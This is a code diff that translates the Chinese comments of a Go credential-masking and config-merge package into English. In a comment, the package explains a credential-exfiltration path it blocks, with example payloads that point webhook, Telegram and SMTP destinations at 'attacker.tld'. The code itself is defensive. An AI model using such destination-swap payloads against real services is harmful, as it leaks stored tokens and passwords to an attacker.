@@ -6,21 +6,26 @@ import (
 	"strings"
 )
 
-// MaskedPrefix 是掩码值的标记前缀。API 回显凭据时用带此前缀的值替换真实内容，
-// 更新接口收到带此前缀的值即理解为「保持库中原值不变」。
+// MaskedPrefix is the marker prefix for masked values. When the API echoes
+// credentials back, real values are replaced with a value carrying this prefix;
+// when the update endpoint receives a value with this prefix, it interprets it
+// as "keep the existing value in the database unchanged".
 //
-// 用前缀而不是空串或某个固定常量，是为了能顺带带上一点可辨识信息
-// （见 MaskedValue），让用户区分得出「这是哪个机器人」而不必重新粘贴密钥。
+// Using a prefix instead of an empty string or a fixed constant lets us attach
+// a small identifying hint (see MaskedValue), so users can tell "which bot
+// this is" without re-pasting the secret.
 const MaskedPrefix = "__masked__"
 
-// MaskedValue 生成一个掩码值：
+// MaskedValue generates a masked value:
 //
-//	"__masked__"              原值太短，不给任何提示
-//	"__masked__:…ab12cd"      带上原值末 6 位作为辨识提示
+//	"__masked__"              the original value is too short; no hint given
+//	"__masked__:…ab12cd"      includes the last 6 chars as an identifying hint
 //
-// 只暴露末 6 位是刻意选择的：Webhook 地址的辨识信息在末段（如企业微信的 key、
-// 飞书的机器人 id），而前缀部分各机器人相同、没有辨识价值。末 6 位不足以
-// 还原凭据，但足以让配置者认出「是我那个群」。
+// Exposing only the last 6 characters is intentional: the distinguishing part of
+// a webhook URL is at the end (such as the WeCom key or Feishu bot ID), while
+// the prefix is identical across bots and has no distinguishing value. The last
+// 6 characters are insufficient to recover the credential, yet enough for the
+// administrator to recognize "that's my group".
 func MaskedValue(secret string) string {
 	if len(secret) <= 6 {
 		return MaskedPrefix
@@ -28,14 +33,17 @@ func MaskedValue(secret string) string {
 	return MaskedPrefix + ":…" + secret[len(secret)-6:]
 }
 
-// IsMasked 报告某个值是否为掩码值（即接口回显后未被修改）。
+// IsMasked reports whether a value is a masked value (i.e., echoed by the API
+// and left unmodified).
 func IsMasked(v string) bool { return strings.HasPrefix(v, MaskedPrefix) }
 
-// MaskConfig 返回配置的副本，把该渠道的凭据字段替换成掩码值。
+// MaskConfig returns a copy of cfg with the channel's credential fields
+// replaced by masked values.
 //
-// 未知渠道类型返回空 map 而不是原配置——宁可让 UI 显示「配置不可用」，
-// 也不要在渠道类型无法识别时把可能含凭据的原始内容整个吐回去。
-// 非凭据字段原样保留，UI 才能正常展示。
+// An unknown channel kind returns an empty map instead of the original config --
+// better to have the UI show "configuration unavailable" than to echo raw
+// content that may contain credentials when the channel kind is unrecognized.
+// Non-credential fields are preserved as-is so the UI can display them normally.
 func MaskConfig(kind string, cfg map[string]any) map[string]any {
 	channel, ok := Get(kind)
 	if !ok {
@@ -51,8 +59,10 @@ func MaskConfig(kind string, cfg map[string]any) map[string]any {
 			out[k] = v
 			continue
 		}
-		// headers 这类嵌套结构整体按一个凭据处理：逐个子键判断需要每个渠道
-		// 再声明一套「哪些子键是凭据」的规则，复杂度远超收益。
+		// Nested structures like headers are treated as a single credential as a whole:
+		// checking sub-keys individually would require each channel to declare another
+		// set of rules for "which sub-keys are credentials", adding complexity far
+		// outweighing the benefit.
 		if s, ok := v.(string); ok {
 			out[k] = MaskedValue(s)
 			continue
@@ -62,62 +72,76 @@ func MaskConfig(kind string, cfg map[string]any) map[string]any {
 	return out
 }
 
-// ErrDestinationChangedWithoutCredentials 表示「目标地址变了，但调用方没有对
-// 凭据字段表态」。返回它而不是默默放行或默默丢弃凭据，理由见 PrepareConfigUpdate。
+// ErrDestinationChangedWithoutCredentials indicates that "the destination
+// changed, but the caller did not take an explicit stance on the credential
+// fields". Returned instead of silently allowing or silently dropping
+// credentials; see PrepareConfigUpdate for rationale.
 type ErrDestinationChangedWithoutCredentials struct {
-	Changed []string // 发生变化的目的地键
-	Missing []string // 未显式表态的凭据键
+	Changed []string // Destination keys that changed
+	Missing []string // Credential keys without an explicit stance
 }
 
 func (e *ErrDestinationChangedWithoutCredentials) Error() string {
-	return "目标地址（" + strings.Join(e.Changed, "、") + "）已变更，请同时重新填写凭据字段（" +
-		strings.Join(e.Missing, "、") + "）：填入新值，或显式留空表示不再需要凭据。" +
-		"原凭据只对旧地址有效，继续沿用等于把它交给新地址。"
+	return "Destination (" + strings.Join(e.Changed, ", ") + ") changed; please also re-enter credential fields (" +
+		strings.Join(e.Missing, ", ") + "): provide new values, or leave them explicitly empty if credentials are no longer needed. " +
+		"Existing credentials are only valid for the old destination; reusing them would send them to the new destination."
 }
 
-// PrepareConfigUpdate 合并渠道配置，并处理「目标地址变更」这一安全敏感情况。
+// PrepareConfigUpdate merges channel config and handles the security-sensitive
+// case of "destination changed".
 //
-// 它替代裸的 MergeConfig 用在渠道更新路径上，解决的是这样一条实测可行的路径：
-// 目标地址（消息发往哪）与凭据（用什么身份发）是两套独立字段，而 MergeConfig
-// 对「未提及的键」一律保留库中原值。于是任何能 PATCH 渠道的人只要**只改地址、
-// 对凭据避而不谈**，就能让服务器把库里的真凭据发到自己控制的端点：
+// It replaces raw MergeConfig on the channel update path to close a proven
+// attack vector: destination (where messages are sent) and credentials (what
+// identity is used to send them) are two separate sets of fields, and
+// MergeConfig keeps stored values for any "unmentioned keys". Thus anyone able
+// to PATCH a channel could **change only the destination while omitting
+// credentials**, causing the server to send stored real credentials to an
+// attacker-controlled endpoint:
 //
-//	webhook  {config:{url:"https://attacker.tld"}}  → 原始 Authorization 头随请求外发
-//	telegram {config:{base_url:"https://attacker.tld"}} → /bot<真Token>/sendMessage
-//	email    {config:{host:"smtp.attacker.tld"}}    → STARTTLS 后交出用户名与密码
+//	webhook  {config:{url:"https://attacker.tld"}}       -> original Authorization header sent with request
+//	telegram {config:{base_url:"https://attacker.tld"}}  -> /bot<real_token>/sendMessage
+//	email    {config:{host:"smtp.attacker.tld"}}         -> username and password handed over after STARTTLS
 //
-// 这条路径完全静默、不依赖重定向（所以拒绝跨主机跳转挡不住它），
-// 而且直接击穿了本包掩码机制的目标——「凭据不回显给浏览器」。
+// This path is completely silent, does not rely on redirects (so blocking
+// cross-host redirects cannot stop it), and directly defeats the masking
+// mechanism's goal of "never echoing credentials to the browser".
 //
-// 规则：只要某个目的地键被改成新值，调用方就必须对**每一个**凭据键显式表态：
-//   - 给出新值 → 用新值
-//   - 显式传空串 → 该字段不再需要凭据（保留清空语义）
-//   - 原样回传掩码值 / 干脆不提这个键 → 拒绝
+// Rule: whenever any destination key is changed to a new value, the caller must
+// explicitly take a stance on **every** credential key:
+//   - Provide a new value -> use the new value
+//   - Explicitly pass an empty string -> credential is no longer needed (preserves clear semantics)
+//   - Echo back a masked value / omit the key altogether -> reject
 //
-// 第三种之所以也拒绝，是因为「掩码值」的含义正是「沿用旧凭据」，而旧凭据
-// 只对旧地址有效。这里刻意不做「自动丢弃凭据」——那对可选凭据字段
-// （webhook 的 headers、email 的 password）会静默变成「鉴权没了但接口返回 200」，
-// 比报错更难排查。宁可让操作者多填一次。
+// The third case is also rejected because a "masked value" means "keep the old
+// credential", and the old credential is only valid for the old destination.
+// We intentionally do not "auto-drop credentials" -- for optional credential
+// fields (webhook headers, email password), that would silently turn into
+// "auth disappeared yet the endpoint returned 200", which is harder to diagnose
+// than an error. Better to make the operator enter it once more.
 func PrepareConfigUpdate(kind string, stored, incoming map[string]any) (map[string]any, error) {
 	channel, ok := Get(kind)
 	if !ok {
-		return nil, fmt.Errorf("渠道类型 %q 未注册", kind)
+		return nil, fmt.Errorf("channel kind %q is not registered", kind)
 	}
 	secrets := channel.SecretKeys()
 	destinations := channel.DestinationKeys()
 
-	// 非字符串的凭据值（如 webhook 的 headers 是个对象）里若嵌着掩码字面量，
-	// 说明调用方把「保持原值」的哨兵塞进了结构体内部。MergeConfig 只认「字符串
-	// 且带前缀」为掩码，这种形态会被当普通对象原样存下去——库里真的落下字面量
-	// "__masked__"，后续鉴权静默失效且没有任何报错。宁可拒掉。
+	// If a non-string credential value (e.g. webhook headers, which is an object)
+	// embeds a masked literal, the caller stuffed the "keep original" sentinel
+	// inside the struct. MergeConfig only recognizes "a string with the prefix"
+	// as masked, so this shape would be persisted verbatim as a regular object --
+	// leaving literal "__masked__" in the database and causing auth to silently
+	// fail with no error. Better to reject it.
 	//
-	// 这个检查必须放在**最前面**：地址没变时会走提前返回，放在后面就等于
-	// 只覆盖了「改地址」这一条路径（第一版就是这么放错的，测试直接抓到了）。
+	// This check MUST come **first**: when the destination hasn't changed, the
+	// function returns early, so putting it later would only cover the
+	// "destination changed" path (the first version got this wrong and tests
+	// caught it).
 	if err := rejectMaskedInContainers(incoming, secrets); err != nil {
 		return nil, err
 	}
 
-	// 找出真正被改掉的目的地键。掩码值等于「没改」。
+	// Find destination keys that actually changed. Masked values count as "unchanged".
 	var changed []string
 	for _, key := range destinations {
 		raw, present := incoming[key]
@@ -133,11 +157,11 @@ func PrepareConfigUpdate(kind string, stored, incoming map[string]any) (map[stri
 		}
 	}
 	if len(changed) == 0 {
-		// 地址没变，走普通合并（掩码值保留原值、空串清空、其余覆盖）。
+		// Destination unchanged; use normal merge (masked keeps stored, empty clears, rest overwrite).
 		return MergeConfig(stored, incoming), nil
 	}
 
-	// 地址变了：要求对每个凭据键显式表态。
+	// Destination changed: require an explicit stance for every credential key.
 	var missing []string
 	for _, key := range secrets {
 		raw, present := incoming[key]
@@ -155,11 +179,13 @@ func PrepareConfigUpdate(kind string, stored, incoming map[string]any) (map[stri
 	return MergeConfig(stored, incoming), nil
 }
 
-// rejectMaskedInContainers 拒绝把掩码哨兵嵌在非字符串结构里提交。
+// rejectMaskedInContainers rejects submitting the masked sentinel nested inside
+// a non-string structure.
 //
-// 掩码机制的前提是「整个值就是个字符串」。像 webhook 的 headers 这种对象字段，
-// 只能整体掩码（写成字符串 "__masked__"）或整体提交；把哨兵塞进对象内部
-// 既表达不了「保持不变」，又会被当成真实值存进库。
+// The masking mechanism assumes "the entire value is a string". Object fields
+// like webhook headers can only be masked as a whole (written as the string
+// "__masked__") or submitted as a whole; stuffing the sentinel inside an object
+// neither expresses "keep unchanged" nor avoids being stored as a real value.
 func rejectMaskedInContainers(incoming map[string]any, secretKeys []string) error {
 	for _, key := range secretKeys {
 		raw, present := incoming[key]
@@ -174,26 +200,31 @@ func rejectMaskedInContainers(incoming map[string]any, secretKeys []string) erro
 			continue
 		}
 		if strings.Contains(string(encoded), MaskedPrefix) {
-			return fmt.Errorf("字段 %s 的内容里含掩码标记 %q：该字段只能整体留空表示沿用、或整体提交新值，不能在结构体内部夹带掩码占位",
+			return fmt.Errorf("field %s contains masked marker %q: this field can only be kept as a whole by leaving it masked or replaced as a whole, not by embedding a masked placeholder inside a structured value",
 				key, MaskedPrefix)
 		}
 	}
 	return nil
 }
 
-// sameConfigValue 比较两个配置值是否等价。用 JSON 序列化比较是为了顺带处理
-// 类型差异——前端提交的端口是 number，而库里读回来的是 float64，直接 == 会误判。
+// sameConfigValue compares two config values for equivalence. Marshaling to
+// JSON handles type differences along the way -- a port submitted by the
+// frontend is a JSON number, while reading from DB yields float64, so direct ==
+// would produce false negatives.
 //
-// 「空」必须先归一化再比较：空串与「键不存在」在这个配置模型里是同一个状态，
-// 因为 MergeConfig 把空串当显式清空、直接 delete 掉该键。不归一化的话，一个
-// 始终留空的可选目的地字段（Telegram 的 base_url 是唯一这样的字段：留空即用
-// 官方地址）会走成这条路径——
+// "Blank" values must be normalized before comparison: an empty string and a
+// "missing key" represent the same state in this config model because
+// MergeConfig treats an empty string as an explicit clear and deletes the key.
+// Without normalization, an optional destination field left blank (Telegram's
+// base_url is the only such field: blank means use the official endpoint) would
+// hit this path:
 //
-//	新建时存下 base_url:""  →  第一次保存被 MergeConfig 删键
-//	→ 第二次保存时 incoming 是 ""、stored 缺键，被判成「地址变了」
-//	→ 凭据是掩码值 → 400「目标地址已变更，请同时重新填写凭据字段」
+//	created with base_url:""  ->  first save deletes the key via MergeConfig
+//	-> second save sends incoming "" while stored lacks the key, flagged as "destination changed"
+//	-> credential is masked -> 400 "Destination changed; please also re-enter credential fields"
 //
-// 此后每次保存都失败，除非用户重新粘贴一遍 Bot Token，而他什么都没改。
+// Every subsequent save would fail unless the user re-pasted the Bot Token,
+// even though they changed nothing.
 func sameConfigValue(a, b any) bool {
 	if isBlankConfigValue(a) && isBlankConfigValue(b) {
 		return true
@@ -206,9 +237,10 @@ func sameConfigValue(a, b any) bool {
 	return string(ra) == string(rb)
 }
 
-// isBlankConfigValue 判定一个配置值是否为「空」。
-// 口径必须与 MergeConfig 的清空判定一致（strings.TrimSpace(s) == ""），
-// 否则会出现「MergeConfig 认为该删、sameConfigValue 认为有值」的夹缝。
+// isBlankConfigValue determines whether a config value is "blank".
+// Criteria must match MergeConfig's clear check (strings.TrimSpace(s) == "");
+// otherwise a gap opens where "MergeConfig thinks it should be deleted, while
+// sameConfigValue thinks it has a value".
 func isBlankConfigValue(v any) bool {
 	if v == nil {
 		return true
@@ -217,18 +249,20 @@ func isBlankConfigValue(v any) bool {
 	return ok && strings.TrimSpace(s) == ""
 }
 
-// MergeConfig 把 incoming 合并到 stored 之上，用于更新渠道配置。
+// MergeConfig merges incoming on top of stored when updating channel config.
 //
-// 规则：
-//   - incoming 里值为掩码的键 → 保留 stored 的原值（用户没改这个字段）
-//   - incoming 里值为空串的键 → 视为显式清空，删除该键
-//   - 其余键 → 用 incoming 的值覆盖
-//   - stored 里有而 incoming 里没有的键 → 保留（局部更新语义）
+// Rules:
+//   - Key in incoming with a masked value -> keep stored value (user didn't change this field)
+//   - Key in incoming with an empty string -> treat as explicit clear, delete key
+//   - Remaining keys -> overwrite with incoming value
+//   - Key in stored absent from incoming -> keep (partial update semantics)
 //
-// 空串是否算「清空」需要明确：前端表单把未填的字段提交为空串，
-// 若把它当成有效值写入，会把「留空以保留原值」的字段真的清掉。
-// 这里选择显式清空，因为要清除一个设错的字段时，用户没有别的表达方式
-// （拖走字段可区分「未提供」与「提供空值」，但 UI 用不到这个区别）。
+// Whether an empty string means "clear" must be explicit: frontend forms submit
+// unfilled fields as empty strings; treating that as a valid value would wipe
+// fields "left blank to keep original". Here we choose explicit clear because
+// users otherwise have no way to clear a misconfigured field (omitting keys
+// could distinguish "not provided" from "empty", but the UI doesn't need that
+// distinction).
 func MergeConfig(stored, incoming map[string]any) map[string]any {
 	out := make(map[string]any, len(stored)+len(incoming))
 	for k, v := range stored {
@@ -237,7 +271,7 @@ func MergeConfig(stored, incoming map[string]any) map[string]any {
 	for k, v := range incoming {
 		if s, ok := v.(string); ok {
 			if IsMasked(s) {
-				continue // 掩码值 = 未修改，保留 stored
+				continue // Masked value = unmodified, keep stored
 			}
 			if strings.TrimSpace(s) == "" {
 				delete(out, k)
